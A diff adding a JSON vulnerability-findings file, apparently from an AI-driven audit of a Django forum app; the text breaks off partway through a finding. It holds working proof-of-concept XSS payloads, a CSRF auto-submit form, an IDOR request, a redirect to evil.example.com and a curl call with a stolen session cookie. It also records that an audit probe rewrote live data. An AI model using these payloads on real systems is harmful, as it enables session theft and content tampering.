@@ -1,0 +1,730 @@
+[
+  {
+    "title": "注册/密码重置视图中 activation key 未转义直接拼入 HTTP 响应导致反射型 XSS",
+    "category": "xss",
+    "cwe": "CWE-79",
+    "severity": "medium",
+    "confidence": "high",
+    "summary": "app/account/views.py 的 register() 与 password_reset() 视图从 URL 捕获 activation_key（urls.py 中正则为 (?P<key>.+)，允许任意字符含斜杠与标签），当 key 在 Register 表中不存在时，代码用 '%' 字符串拼接把原始 key 直接拼进 HttpResponseForbidden 的 HTML 响应体，无任何 HTML 转义，也未设置 Content-Type/字符集过滤，形成反射型 XSS。动态验证已确认：GET /account/register/invalidkey<b>XSS</b>/ 与 /account/password/reset/invalidkey<b>XSS</b>/ 均返回 403 且响应体原样包含 <b>XSS</b>。",
+    "source": "URL 路径参数 key（account/urls.py: ^register/(?P<key>.+)/$ 与 ^password/reset/(?P<key>.+)/$），完全由匿名用户控制",
+    "sink": "app/account/views.py:102 与 :208 的 HttpResponseForbidden(u'<h1>错误的 Key ： %s </h1>' % key) HTML 拼接输出",
+    "preconditions": "无需认证，匿名用户构造恶意链接即可（需要诱导受害者点击）",
+    "impact": "在不要求登录的注册/密码重置页面形成反射型 XSS，可在站点域内执行任意 JS（若受害者是已登录管理员则可进一步接管会话/权限）；也可用于钓鱼。",
+    "remediation": "不要拼接 HTML 字符串：使用 render_to_response 模板渲染（模板自动转义），或对 key 使用 django.utils.html.escape()；同时给错误响应设置显式且不含 HTML 的 Content-Type，或将 URL 正则收紧为 ^[a-f0-9]{40}$ 并在视图里先校验 SHA1_RE 再查询。",
+    "evidence": [
+      {
+        "path": "app/account/views.py",
+        "line": 102,
+        "end_line": 102,
+        "quote": "        return HttpResponseForbidden(u'<h1>错误的 Key ： %s </h1>' % key)"
+      },
+      {
+        "path": "app/account/views.py",
+        "line": 208,
+        "end_line": 208,
+        "quote": "        return HttpResponseForbidden(u'<h1>错误的 Key ： %s </h1>' % key)"
+      },
+      {
+        "path": "app/account/urls.py",
+        "line": 8,
+        "end_line": 8,
+        "quote": "    url(r'^register/(?P<key>.+)/$', 'register', name='complete_register'),"
+      }
+    ],
+    "dynamic_evidence": "GET /account/register/invalidkey<b>XSS</b>/ -> 403 text/html, body: <h1>错误的 Key ： invalidkey<b>XSS</b> </h1>；GET /account/password/reset/invalidkey<b>XSS</b>/ -> 403 同样原样反射",
+    "id": "F-001",
+    "review": {
+      "verdict": "confirmed",
+      "reason": "独立复核：views.py:102/208 确实用 '%' 字符串拼接把 key 直接写入 HttpResponseForbidden，完全是 HttpResponse 而非模板渲染，因此不经过 Django 自动转义；urls.py:8/13 正则为 (?P<key>.+) 允许任意字符。动态探测 /account/register/invalidkey%3Cb%3EXSS%3C%2Fb%3E/ 返回 403 且 content-type text/html，响应体原样含 <b>XSS</b>，反射确认。severity medium 合理。",
+      "evidence": [
+        {
+          "path": "app/account/views.py",
+          "line": 102,
+          "end_line": 102,
+          "quote": "        return HttpResponseForbidden(u'<h1>错误的 Key ： %s </h1>' % key)"
+        },
+        {
+          "path": "app/account/urls.py",
+          "line": 8,
+          "end_line": 8,
+          "quote": "    url(r'^register/(?P<key>.+)/$', 'register', name='complete_register'),"
+        },
+        {
+          "path": "app/account/views.py",
+          "line": 208,
+          "end_line": 208,
+          "quote": "        return HttpResponseForbidden(u'<h1>错误的 Key ： %s </h1>' % key)"
+        }
+      ]
+    },
+    "poc": "**前置**：匿名；需要受害者点击/打开构造的链接（反射型）。\n\n```python\nimport httpx, urllib.parse\nbase = \"http://192.168.229.128:8001\"  # 替换为目标地址\npayload = \"<script>document.title='SECAGENT_REFLECTED_XSS';document.body.insertAdjacentHTML('afterbegin','<h1 id=secagent-reflected>SECAGENT_REFLECTED_XSS</h1>')</script>\"\nurl = base + \"/account/register/\" + urllib.parse.quote(payload, safe=\"\") + \"/\"\nr = httpx.get(url, timeout=20)\nprint(r.status_code, r.text)\nprint(url)   # 用浏览器打开该 URL\n```\n\n`/account/password/reset/<payload>/` 是同一缺陷的第二个入口。\n\n**预期触发**：HTTP 403、`Content-Type: text/html`，响应体中包含未转义的原始 `<script>` 标签，浏览器将其作为脚本执行。",
+    "verification": {
+      "status": "verified",
+      "method": "manual lab (HTTP 403 + Chromium execution)",
+      "observed": "匿名 httpx：`GET /account/register/%3Cscript%3E...%3C%2Fscript%3E/` 返回 403、`text/html; charset=utf-8`，响应体原样包含 `<script>...`；`/account/password/reset/...` 同样 403 反射。Chromium 打开该 URL 后 `document.title` 变为 `SECAGENT_REFLECTED_XSS`，并出现 `h1#secagent-reflected`（截图见 artifact）。",
+      "artifact": "runs/ylinux_old/poc_screenshots/f001_reflected_xss.png; runs/ylinux_old/poc_lab_results.json#F-001",
+      "screenshot": "poc_screenshots/f001_reflected_xss.png",
+      "screenshot_caption": "反射型 XSS 在 Chromium 中执行：document.title 被改为 SECAGENT_REFLECTED_XSS，页面出现 h1#secagent-reflected"
+    }
+  },
+  {
+    "category": "xss",
+    "confidence": "high",
+    "cwe": "CWE-79",
+    "evidence": [
+      {
+        "path": "app/wiki/views.py",
+        "line": 459,
+        "end_line": 459,
+        "quote": "    post.body = post_body"
+      },
+      {
+        "path": "app/wiki/views.py",
+        "line": 449,
+        "end_line": 449,
+        "quote": "def editPostAJAX(request, postID):"
+      },
+      {
+        "path": "app/ydata/models.py",
+        "line": 260,
+        "end_line": 260,
+        "quote": "            self.body_html = Markdown(extensions=['fenced_code']).convert(ylinux_text_filter(self.body))"
+      },
+      {
+        "path": "app/wiki/utils.py",
+        "line": 18,
+        "end_line": 18,
+        "quote": "  <p>{{ post.body_html|safe }}</p>"
+      }
+    ],
+    "impact": "任何已登录用户可对全站帖子执行存储型 XSS，窃取其他用户（含管理员）会话 Cookie、以受害者身份执行任意操作，或伪造内容。",
+    "preconditions": "需要一个普通注册/登录账号（含自助注册），对目标 postID 无需任何所有权（同仓库 editPostAJAX 缺失对象级授权，见另一条发现）。",
+    "remediation": "所有回复/帖子存储路径统一使用 Markdown(..., safe_mode='escape') 或引入 HTML 白名单净化（如 bleach）；markup='none' 分支不应跳过安全处理；ylinux_text_filter 插入的附件/主题名需 HTML 转义；不要用 |safe 输出未净化内容；并修复 object 级授权。",
+    "severity": "high",
+    "sink": "ydata/models.py:260 Post.save() 中 markup='none' 分支调用 Markdown 时未指定 safe_mode，且其后未净化；wiki/utils.py:18 模板以 |safe 原样输出 body_html",
+    "source": "request.POST['body']（wiki/views.py:432 replayAJAX 与 :456 editPostAJAX），以及 ydata/forms.py:46 AddPostForm 同样 markup='none'，均来自普通登录用户的纯文本/HTML 输入",
+    "summary": "回复正文存储路径绕过了 Markdown 安全模式：replayAJAX() 与 AddPostForm.save() 都以 markup='none' 创建 Post，而 Post.save() 的 'none' 分支调用 Markdown(extensions=['fenced_code']).convert(...) 时未传 safe_mode（默认 False，即保留原始 HTML），输出结果直接写入 Post.body_html；渲染侧 wiki/utils.py 的 POST_MAIN 模板使用 {{ post.body_html|safe }}，wiki/topic.html 也用 {{ POST_HTML|safe }}，所以任何登录用户只要在回复正文中写入 <script>/<img onerror=...> 即可实现存储型 XSS（仅 'markdown' 分支用了 safe_mode='escape'，可对比）。（同类问题也存在于 Topic.save_file() -> Markdown 未传 safe_mode，而 topics 的 body_html 在 templates/wiki/topic.html:54 以 |safe 渲染；但主题需要登录用户且路径不同，此处以回复路径为主证据。）",
+    "title": "回复正文以 markup='none' 存入库时 Markdown 未启用 safe_mode，配合模板 |safe 形成存储型 XSS",
+    "id": "F-002",
+    "dynamic_evidence": "",
+    "review": {
+      "verdict": "confirmed",
+      "reason": "独立核实：wiki/views.py:435 明确以 markup='none' 创建 Post（replayAJAX，仅要求已登录，:399），Post.save() 的 'none' 分支 ydata/models.py:260 调用 Markdown(extensions=['fenced_code']).convert(...)，lib/markdown/__init__.py:188 默认 safe_mode=False 表示保留原始 HTML，而对比 :256 的 markdown 分支显式传 safe_mode='escape'。输出侧 wiki/utils.py:18 及 templates/wiki/replayAJAX.html:16、post.html:12 均用 {{ ...body_html|safe }}，因此 <script>/<img onerror> 可执行，存储型 XSS 成立。ylinux_text_filter(models.py:408) 也把附件名原样拼进 HTML，进一步佐证。severity high 合理。",
+      "evidence": [
+        {
+          "path": "app/ydata/models.py",
+          "line": 260,
+          "end_line": 260,
+          "quote": "            self.body_html = Markdown(extensions=['fenced_code']).convert(ylinux_text_filter(self.body))"
+        },
+        {
+          "path": "app/ydata/models.py",
+          "line": 256,
+          "end_line": 256,
+          "quote": "            self.body_html = unicode(Markdown(self.body, safe_mode='escape'))"
+        },
+        {
+          "path": "app/wiki/utils.py",
+          "line": 18,
+          "end_line": 18,
+          "quote": "  <p>{{ post.body_html|safe }}</p>"
+        }
+      ]
+    },
+    "poc": "**前置**：任意已登录、可回复主题的用户（普通账号即可）。\n\n```python\nimport httpx\nbase = \"http://192.168.229.128:8001\"  # 替换为目标地址\npayload = '''<img src=x onerror=\"document.title='SECAGENT_STORED_XSS';document.body.insertAdjacentHTML('afterbegin','<h1 id=secagent-poc>SECAGENT_STORED_XSS</h1>')\">'''\ns = httpx.Client(base_url=base)\ns.get(\"/account/login/\")\nr = s.post(\"/account/login/\", data={\"username\": \"<USER>\", \"password\": \"<PASS>\"})\nr.raise_for_status()\nr = s.post(\"/wiki/topic/<TOPIC_ID>/replayAJAX/\", data={\"body\": payload})\nprint(r.status_code)\nprint(httpx.get(base + \"/wiki/topic/<TOPIC_ID>/\").text)\n# 用浏览器打开 base + \"/wiki/topic/<TOPIC_ID>/\"\n```\n\n`replayAJAX` 与 `AddPostForm.save` 把回复写成 `markup='none'`；`Post.save()` 的该分支调用 Markdown 时未传 `safe_mode`，模板/`render_post` 又以 `|safe` 输出。\n\n**预期触发**：回复创建成功（200），主题页 HTML 中出现未经净化的 `onerror`; 浏览器执行后修改标题并插入标记节点。",
+    "verification": {
+      "status": "verified",
+      "method": "manual lab (HTTP + Chromium execution)",
+      "observed": "在专用测试目录里以管理员创建主题 #1、回复 #1，回复 body 为可执行的 `<img src=x onerror=...>`；匿名 `GET /wiki/topic/1/` 返回 200，HTML 中呈现 `onerror` 属性；Chromium 打开后 `document.title=SECAGENT_STORED_XSS`，并出现 `h1#secagent-poc`（截图）。测试主题与专用目录随后被清理，清理触发应用级联删除的情况见附录 C。",
+      "artifact": "runs/ylinux_old/poc_screenshots/f002_stored_xss.png; runs/ylinux_old/poc_lab_results.json#manual_browser_checks.F-002; runs/ylinux_old/manual_notes.md#C.2",
+      "screenshot": "poc_screenshots/f002_stored_xss.png",
+      "screenshot_caption": "存储型 XSS 在 Chromium 中执行：markup='none' 回复中的 img/onerror 被处理并执行，出现 h1#secagent-poc"
+    }
+  },
+  {
+    "category": "access_control",
+    "confidence": "high",
+    "cwe": "CWE-639",
+    "evidence": [
+      {
+        "path": "app/wiki/views.py",
+        "line": 449,
+        "end_line": 449,
+        "quote": "def editPostAJAX(request, postID):"
+      },
+      {
+        "path": "app/wiki/views.py",
+        "line": 451,
+        "end_line": 451,
+        "quote": "    post = get_object_or_404(Post, pk = postID)"
+      },
+      {
+        "path": "app/wiki/views.py",
+        "line": 459,
+        "end_line": 459,
+        "quote": "    post.body = post_body"
+      },
+      {
+        "path": "app/wiki/views.py",
+        "line": 277,
+        "end_line": 277,
+        "quote": "    if post.user != request.user:"
+      }
+    ],
+    "impact": "任何登录用户可修改/删除/隐藏他人主题与回复，完全破坏站点内容完整性与所有权模型（与存储型 XSS 组合时还可向他人帖子注入恶意内容）。",
+    "preconditions": "需要一个普通登录账号；只需知道/遍历 postID 或 topicID（自增整数）。",
+    "remediation": "在 editPostAJAX 中加上与 del_post 相同的对象级校验：if post.user != request.user: return HttpResponseForbidden(...)（并结合 ydata.edit_post 等权限判断）；manage_topic/del_post 等敏感状态变更应改为 POST + CSRF token，并做所有权/权限校验。",
+    "severity": "high",
+    "sink": "app/wiki/views.py:449-460 editPostAJAX 无 post.user != request.user 校验，直接 post.body = post_body; post.save()",
+    "source": "URL 路径参数 postID（wiki/urls.py: ^post/(?P<postID>\\d+)/editAJAX/$）与 POST 体 body",
+    "summary": "editPostAJAX 仅用 @login_required 保护，未做任何对象级授权校验：取到任意 Post 后直接覆盖 post.body 并保存（进而重算 body_html）。对比同文件 del_post()（:277）和 edit_topic()（:217）都检查了 post.user != request.user，可证明这是遗漏的权限检查。因此任何登录用户可编辑任意他人帖子（IDOR）。",
+    "title": "editPostAJAX 缺失任意对象所有权校验，已登录用户可修改他人帖子内容（IDOR）",
+    "id": "F-003",
+    "dynamic_evidence": "",
+    "review": {
+      "verdict": "confirmed",
+      "reason": "独立核实：app/wiki/views.py:447-465 中 editPostAJAX 仅有 @login_required 与 @render_to，取 get_object_or_404(Post, pk=postID) 后在第 456-460 行直接 post.body = post_body; post.save()，确实没有任何 post.user != request.user 判断；对比同文件 del_post(:277) 与 edit_topic(:217) 均有所有权校验，证明是遗漏。urls.py:54 的 postID 为自增整数，普通登录用户可遍历，IDOR 成立。唯一需纠正的是影响表述略夸大：manage_topic/del_post 已有所有权校验，本处仅能“修改他人帖子”，不能直接删除/隐藏他人主题。",
+      "evidence": [
+        {
+          "path": "app/wiki/views.py",
+          "line": 451,
+          "end_line": 451,
+          "quote": "    post = get_object_or_404(Post, pk = postID)"
+        },
+        {
+          "path": "app/wiki/views.py",
+          "line": 459,
+          "end_line": 459,
+          "quote": "    post.body = post_body"
+        },
+        {
+          "path": "app/wiki/views.py",
+          "line": 277,
+          "end_line": 277,
+          "quote": "    if post.user != request.user:"
+        }
+      ]
+    },
+    "poc": "**前置**：两个账号——目标内容的作者账号，以及攻击者的普通登录账号；需要目标 postID（自增整数）。\n\n```python\nimport httpx\nbase = \"http://192.168.229.128:8001\"  # 替换为目标地址\ns = httpx.Client(base_url=base)\ns.get(\"/account/login/\")\ns.post(\"/account/login/\", data={\"username\": \"<LOW_PRIV_USER>\", \"password\": \"<PASS>\"})\nr = s.post(\"/wiki/post/<POST_ID>/editAJAX/\", data={\"body\": \"SECAGENT_IDOR_MODIFIED_BY_LOW_PRIV_USER\"})\nprint(r.status_code)\nprint(httpx.get(base + \"/wiki/topic/<TOPIC_ID>/\").text)\n```\n\n**预期触发**：非作者普通用户 POST 成功（200），被改正文出现在公共主题页；`editPostAJAX` 只有 `@login_required`，没有 `post.user != request.user` 校验（对比 `del_post`）。",
+    "verification": {
+      "status": "verified",
+      "method": "manual lab (HTTP with low-privilege test user)",
+      "observed": "管理员创建临时普通用户（未设 is_staff/is_superuser），该用户登录后用 `POST /wiki/post/1/editAJAX/` 修改管理员创建的回复 → 200；匿名 `GET /wiki/topic/1/` 出现 `SECAGENT_IDOR_MODIFIED_BY_LOW_PRIV_USER`。随后该普通用户通过 XML-RPC 删除测试主题成功（同时验证 F-008）。测试目录在删除时被级联删除，见附录 C。",
+      "artifact": "runs/ylinux_old/poc_lab_results.json#F-003",
+      "screenshot": "poc_screenshots/f003_evidence.png",
+      "screenshot_caption": "验证记录截图：普通用户通过 editPostAJAX 修改管理员创建的回复（由实际 HTTP 结果生成）"
+    }
+  },
+  {
+    "category": "open_redirect",
+    "confidence": "high",
+    "cwe": "CWE-601",
+    "evidence": [
+      {
+        "path": "app/account/views.py",
+        "line": 58,
+        "end_line": 58,
+        "quote": "    previous_url = request.GET.get('next')"
+      },
+      {
+        "path": "app/account/views.py",
+        "line": 60,
+        "end_line": 60,
+        "quote": "    return HttpResponseRedirect(previous_url or '/')"
+      },
+      {
+        "path": "app/account/views.py",
+        "line": 44,
+        "end_line": 44,
+        "quote": "        request.session['login_redirect_url'] = request.GET.get('next')"
+      }
+    ],
+    "impact": "可用于钓鱼链接（攻击者以站点域名构造 /account/logout/?next=//evil/ 使受害者跳转至伪装页面），也可用于绕过外部链接白名单；动态验证 Location 确实跳转至外部域名。",
+    "preconditions": "无需认证；目标 URL 使用 //host/path 或双斜杠形式（Django 1.x HttpResponseRedirect 允许协议相对 URL）。",
+    "remediation": "重定向目标必须校验：只允许本站相对路径（如以 '/' 开头且不以 '//' 开头），或使用 django.utils.http.url_has_allowed_host_and_scheme() / is_safe_url() 校验 next 参数；不合法时回退到 '/'。登录后使用的 login_redirect_url 同样需要该校验。",
+    "severity": "medium",
+    "sink": "app/account/views.py:60 HttpResponseRedirect(previous_url or '/') 未校验 next 参数（登录后 :38 使用 session['login_redirect_url'] 同样未校验）",
+    "source": "GET 参数 next（app/account/views.py:58）与登录页 GET 参数 next（:44 存入 session 后于 :38 使用）",
+    "summary": "account.logout 视图直接把未校验的 GET 参数 next 作为 HttpResponseRedirect 的目标（previous_url or '/'），未做任何同源/相对路径校验；同样，login() 把 request.GET['next'] 存入 session['login_redirect_url']，登录成功后（:38）也无校验地用作重定向目标。匿名用户只要能让受害者访问构造的链接即可被重定向到任意外部站点。",
+    "title": "登录/登出视图未校验 next 参数，存在开放重定向",
+    "id": "F-004",
+    "dynamic_evidence": "",
+    "review": {
+      "verdict": "confirmed",
+      "reason": "独立动态验证：GET /account/logout/?next=//evil.example.com/x 返回 302 且 location: http://evil.example.com/x，证明 account/views.py:58-60 未做任何同源/相对路径校验即可跳转到外部域。登录路径 :44 把 request.GET['next'] 原样存入 session，:38 直接用于 HttpResponseRedirect，同样无校验，属同一缺陷。medium 定级合理（需用户点击构造链接）。",
+      "evidence": [
+        {
+          "path": "app/account/views.py",
+          "line": 60,
+          "end_line": 60,
+          "quote": "    return HttpResponseRedirect(previous_url or '/')"
+        },
+        {
+          "path": "app/account/views.py",
+          "line": 44,
+          "end_line": 44,
+          "quote": "        request.session['login_redirect_url'] = request.GET.get('next')"
+        },
+        {
+          "path": "app/account/views.py",
+          "line": 38,
+          "end_line": 38,
+          "quote": "                        return HttpResponseRedirect(request.session.get('login_redirect_url','/') or '/')"
+        }
+      ]
+    },
+    "poc": "**前置**：匿名链接即可；登录后的路径需要受害者完成登录。\n\n```bash\nBASE=http://192.168.229.128:8001\ncurl -si \"$BASE/account/logout/?next=//evil.example.com/x\"\n```\n\n```python\nimport httpx\ns = httpx.Client(base_url=\"http://192.168.229.128:8001\", follow_redirects=False)\ns.get(\"/account/login/?next=//evil.example.com/poc-login\")\nr = s.post(\"/account/login/\", data={\"username\": \"<USER>\", \"password\": \"<PASS>\"})\nprint(r.status_code, r.headers.get(\"location\"))\n```\n\n**预期触发**：`/account/logout/` 立即返回 302，Location 为外部域；登录成功后也重定向到 session 中保存的 `next` 外部 URL。",
+    "verification": {
+      "status": "verified",
+      "method": "manual lab (HTTP, anonymous + authenticated)",
+      "observed": "匿名 `GET /account/logout/?next=//evil.example.com/x` → 302，`Location: http://evil.example.com/x`；以有效账号先 `GET /account/login/?next=//evil.example.com/poc-login` 再 POST 登录 → 302，`Location: http://evil.example.com/poc-login`。两个入口均复现。",
+      "artifact": "runs/ylinux_old/poc_lab_results.json#F-004-logout; same file #F-004-login",
+      "screenshot": "poc_screenshots/f004_evidence.png",
+      "screenshot_caption": "验证记录截图：logout 与 login 的 next 均返回 302 到外部域（由实际 HTTP 结果生成）"
+    }
+  },
+  {
+    "category": "csrf",
+    "confidence": "high",
+    "cwe": "CWE-352",
+    "evidence": [
+      {
+        "path": "settings.py",
+        "line": 98,
+        "end_line": 98,
+        "quote": "MIDDLEWARE_CLASSES = ("
+      },
+      {
+        "path": "settings.py",
+        "line": 102,
+        "end_line": 102,
+        "quote": "    'ylinux.app.sessions.middleware.SessionMiddleware',"
+      },
+      {
+        "path": "app/wiki/views.py",
+        "line": 456,
+        "end_line": 456,
+        "quote": "    post_body = request.POST.get('body', None)"
+      },
+      {
+        "path": "app/admin/views.py",
+        "line": 343,
+        "end_line": 343,
+        "quote": "def del_catalog (request, id):"
+      },
+      {
+        "path": "templates/wiki/ajax_add_topic.html",
+        "line": 56,
+        "end_line": 56,
+        "quote": "{% csrf_token %}"
+      }
+    ],
+    "impact": "攻击者可用一个恶意页面以受害者（含管理员）身份执行任意状态变更：发帖/删主题、删权限/用户/目录、群发邮件、调用 /admin/reboot/ 重启服务，甚至通过增删权限提升自我权限。",
+    "preconditions": "需诱骗已登录用户（管理员效果最佳）访问攻击者控制的页面；无需获取任何凭据。",
+    "remediation": "在 MIDDLEWARE_CLASSES 中启用 CSRF 中间件（Django 1.2+ 为 django.middleware.csrf.CsrfViewMiddleware，或旧版的 CsrfMiddleware），所有 POST 表单/ AJAX 请求携带 csrfmiddlewaretoken/X-CSRFToken，模板中统一使用 {% csrf_token %}；将 del_*/manage_topic/logout 等状态变更操作从 GET 改为 POST；XML-RPC 接口可单独 csrf_exempt 但需保留自身鉴权。",
+    "severity": "high",
+    "sink": "settings.py:98-104 MIDDLEWARE_CLASSES 未包含 CSRF 中间件，所有状态变更请求无 token 校验；且大量状态变更（如 admin/views.py:343 del_catalog、wiki/views.py:238 manage_topic、account/views.py:55 logout）直接以 GET 链接触发",
+    "source": "跨站请求（受害者浏览器发起的 POST/GET），模板中唯一的 {% csrf_token %}（templates/wiki/ajax_add_topic.html:56）在无中间件时不会产生任何校验",
+    "summary": "项目自定义的 MIDDLEWARE_CLASSES 只有 CommonMiddleware、自定义的 SessionMiddleware 与 AuthenticationMiddleware，没有启用任何 CSRF 防护中间件（settings.py:98-104）。同时代码中存在大量状态变更入口：wiki/views.py 的 replayAJAX/editPostAJAX/del_post/manage_topic、ydata/views.py 的 upload_single_file、admin/views.py 中所有的 add_/edit_/del_/push_news/email_to_all，以及 /admin/reboot 等。模板 templates/wiki/ajax_add_topic.html 里写了 {% csrf_token %}，但因缺少中间件该 token 选项不会起到校验作用。即使有 POST 表单也无 token 校验，加上删除/管理操作直接用链接（GET）触发，构成全站性的 CSRF。",
+    "title": "未启用 CSRF 中间件，全站状态变更接口（含管理员删除/重启操作）均可被跨站伪造",
+    "id": "F-005",
+    "dynamic_evidence": "",
+    "review": {
+      "verdict": "confirmed",
+      "reason": "独立核实：settings.py:98-104 的 MIDDLEWARE_CLASSES 只有 CommonMiddleware 与自定义 Session/Authentication 中间件，无 django.middleware.csrf.CsrfViewMiddleware（也无旧版 CsrfMiddleware）；全仓库搜索 csrf 仅在 xmlrpc 的 @csrf_exempt 与一个模板标签出现，说明全站无 token 校验。同时 admin/views.py:343 del_catalog 在 GET 下直接 catalog.delete()，:359 reboot 类似，wiki/views.py:238 manage_topic 亦由 GET 触发，故 CSRF 影响（含管理员操作）描述与代码相符。",
+      "evidence": [
+        {
+          "path": "settings.py",
+          "line": 98,
+          "end_line": 98,
+          "quote": "MIDDLEWARE_CLASSES = ("
+        },
+        {
+          "path": "app/admin/views.py",
+          "line": 353,
+          "end_line": 353,
+          "quote": "    catalog.delete()"
+        }
+      ]
+    },
+    "poc": "**前置**：受害者已登录；攻击页面与目标不同源（下例为自动提交表单）。\n\n```html\n<form action=\"http://192.168.229.128:8001/wiki/post/<POST_ID>/editAJAX/\" method=\"POST\">\n  <input type=\"hidden\" name=\"body\" value=\"SECAGENT_CSRF_POC\">\n</form>\n<script>document.forms[0].submit()</script>\n```\n\n也可以直接用已窃取的会话 cookie 证明服务端不要求 CSRF token：\n\n```bash\nBASE=http://192.168.229.128:8001\ncurl -si -b \"sessionid=<VICTIM_SESSIONID>\"   -d \"body=SECAGENT_CSRF_POC\"   \"$BASE/wiki/post/<POST_ID>/editAJAX/\"\n```\n\n**预期触发**：没有任何 `csrfmiddlewaretoken`/`csrftoken` 的状态变更请求被接受并写库；`MIDDLEWARE_CLASSES` 中没有 CSRF 中间件。",
+    "verification": {
+      "status": "verified",
+      "method": "manual lab (HTTP) + debug-page evidence",
+      "observed": "匿名 500 调试页回显 `MIDDLEWARE_CLASSES` 仅含 CommonMiddleware、自定义 SessionMiddleware、自定义 AuthenticationMiddleware，无 CSRF 中间件。与 F-003 同一次测试中，临时普通用户的已认证 POST `/wiki/post/1/editAJAX/` 未携带 csrf token、cookie jar 中也只有 `sessionid`，仍被接受（200）并修改内容。未在浏览器中做跨站端到端复现；现代浏览器的 SameSite=Lax 默认会限制跨站 POST 携带 cookie，但该应用大量状态变更 GET（如 logout、管理端删除/reboot）不受此限制，缺失 CSRF 校验由服务端/调试页验证。",
+      "artifact": "runs/ylinux_old/poc_lab_results.json#F-005",
+      "screenshot": "poc_screenshots/f005_evidence.png",
+      "screenshot_caption": "验证记录截图：调试页显示无 CSRF 中间件；无 token 的已认证 POST 仍成功（由实际 HTTP 结果生成）"
+    }
+  },
+  {
+    "category": "access_control",
+    "confidence": "high",
+    "cwe": "CWE-862",
+    "evidence": [
+      {
+        "path": "app/ylab/views.py",
+        "line": 37,
+        "end_line": 37,
+        "quote": "def update_post_profile(req):"
+      },
+      {
+        "path": "app/ylab/views.py",
+        "line": 39,
+        "end_line": 39,
+        "quote": "    posts = Post.objects.all()"
+      },
+      {
+        "path": "app/ylab/views.py",
+        "line": 46,
+        "end_line": 46,
+        "quote": "        p.save()"
+      },
+      {
+        "path": "app/ylab/urls.py",
+        "line": 8,
+        "end_line": 8,
+        "quote": "    url(r'^update_post_profile$', 'update_post_profile', name='update_post_profile'),"
+      }
+    ],
+    "impact": "匿名用户一次请求即可修改全站所有帖子的 touser 归属、并把 updated 时间回退为 created，造成数据完整性与隐私泄露（touser 用于通知接收者）及访问统计逻辑失效。",
+    "preconditions": "无需认证、无需任何参数，直接访问 /lab/update_post_profile 即可触发（GET）。",
+    "remediation": "为该调试视图加上 @login_required 与 @permission_required(...)（或仅限 DEBUG 环境并经 INTERNAL_IPS 限制）；生产环境删除调试/维护性视图，尤其不得以 GET 提供状态变更。",
+    "severity": "high",
+    "sink": "app/ylab/views.py:37-48 update_post_profile 无任何鉴权装饰器却遍历全量 Post 并 p.save()",
+    "source": "匿名 HTTP GET 请求 /lab/update_post_profile（ylab/urls.py:8，无参数）",
+    "summary": "app/ylab/views.py 的 update_post_profile 是一个批量数据修复调试视图，它遍历 Post.objects.all() 重算 touser、把 updated 回写为 created 并保存，但完全没有 @login_required/@permission_required 保护，也没有 DEBUG 开关。ylab/urls.py 将其映射到 ^update_post_profile$（末尾无斜杠，任何人均可 GET 触发；JS 的 POST 无关）。同文件的 upload_single_file、time 也同样无鉴权。",
+    "title": "未鉴权的调试视图 /lab/update_post_profile 允许匿名用户批量修改全站帖子数据",
+    "id": "F-006",
+    "dynamic_evidence": "",
+    "review": {
+      "verdict": "confirmed",
+      "reason": "独立核实：app/ylab/views.py:37-48 的 update_post_profile 无任何 @login_required/@permission_required 装饰器（同文件第 9 行虽然导入了装饰器但未使用），直接遍历 Post.objects.all() 改 touser/updated 并 p.save()；ylab/urls.py:8 将其挂在 /lab/ 下，urls.py:31 include('ylinux.app.ylab.urls')。动态探测 GET /lab/update_post_profile 返回 200 且响应体为“更新 posts 完成!”，证明匿名用户（未带任何凭据）即可触发该批量写入。severity high 合理。",
+      "evidence": [
+        {
+          "path": "app/ylab/views.py",
+          "line": 37,
+          "end_line": 37,
+          "quote": "def update_post_profile(req):"
+        },
+        {
+          "path": "app/ylab/views.py",
+          "line": 46,
+          "end_line": 46,
+          "quote": "        p.save()"
+        },
+        {
+          "path": "app/ylab/urls.py",
+          "line": 8,
+          "end_line": 8,
+          "quote": "    url(r'^update_post_profile$', 'update_post_profile', name='update_post_profile'),"
+        }
+      ]
+    },
+    "poc": "**前置**：匿名；**该方法会修改数据库，不是无害探测**。\n\n```bash\ncurl -si http://192.168.229.128:8001/lab/update_post_profile\n```\n\n**预期触发**：HTTP 200，响应体 `更新 posts 完成!`；服务端遍历所有 Post，重算 `touser`、把 `updated` 写回 `created` 并 `save()`。",
+    "verification": {
+      "status": "verified",
+      "method": "manual HTTP (executed once by the reviewer probe)",
+      "observed": "最终 Agent 运行的复核端调用过 `GET /lab/update_post_profile`：200，响应体 `更新 posts 完成!`；该 GET 实际重写了全站 Post 元数据（trace + docs/VALIDATION.md §5）。因此后续没有再次调用，避免重复副作用。",
+      "artifact": "runs/ylinux_old/trace.jsonl (reviewer http_probe); docs/VALIDATION.md section 5",
+      "screenshot": "poc_screenshots/f006_evidence.png",
+      "screenshot_caption": "验证记录截图：匿名 GET /lab/update_post_profile 返回 200 并写库（来自 Agent 复核 trace，未重复执行）"
+    }
+  },
+  {
+    "category": "misconfiguration",
+    "confidence": "high",
+    "cwe": "CWE-489",
+    "evidence": [
+      {
+        "path": "settings.py",
+        "line": 18,
+        "end_line": 18,
+        "quote": "DEBUG = True"
+      },
+      {
+        "path": "urls.py",
+        "line": 60,
+        "end_line": 60,
+        "quote": "    urlpatterns += patterns ('',"
+      },
+      {
+        "path": "urls.py",
+        "line": 61,
+        "end_line": 61,
+        "quote": "        (r'^ymedia/(?P<path>.*)$', 'django.views.static.serve',"
+      },
+      {
+        "path": "urls.py",
+        "line": 62,
+        "end_line": 62,
+        "quote": "         {'document_root': settings.MEDIA_ROOT, 'show_indexes': True}),"
+      }
+    ],
+    "impact": "泄露服务器路径、代码片段、请求上下文与部分配置（数据库/邮箱等可能出现在设置表格中），为后续攻击提供情报；目录索引列出 MEDIA_ROOT 下全部文件（含上传区 ydata/attachments、ydata/topics 下的帖子原始内容与 HTML）。",
+    "preconditions": "无需认证；仅需能触发任意服务器异常（如带非法参数的 URL）或请求 /ymedia/ 子目录。",
+    "remediation": "生产环境将 DEBUG=False（TEMPLATE_DEBUG=同值），并把 INTERNAL_IPS 限定为本地；静态文件交由前端 Web 服务器（nginx/apache）提供，删除 urls.py 中基于 DEBUG 的 django.views.static.serve 路由，尤其在部署时不要使用 show_indexes=True。",
+    "severity": "high",
+    "sink": "settings.py:18 DEBUG=True（驱动详细异常页）+ urls.py:59-63 在 DEBUG 下暴露带 show_indexes=True 的静态目录服务",
+    "source": "匿名请求任意含非法参数的 URL（如 /wiki/query_update/<超大数字>/ajax/）触发未捕获异常；直接请求 /ymedia/js/ 获取目录列表",
